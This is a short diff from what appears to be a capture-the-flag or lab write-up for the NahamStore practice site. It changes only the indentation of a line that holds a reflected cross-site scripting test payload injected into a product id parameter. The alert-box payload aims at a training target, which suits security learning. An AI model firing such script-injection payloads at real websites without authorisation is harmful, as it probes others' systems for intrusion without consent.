@@ -13,7 +13,7 @@ will use this payload over her
 
 # 2
 
-http://nahamstore.thm/product?id=<script>alert(1)</script>
+    http://nahamstore.thm/product?id=<script>alert(1)</script>
 
 <img width="1599" height="823" alt="1" src="https://github.com/user-attachments/assets/1e4fbbc0-824f-4ea1-800a-b151870231c7" />
 
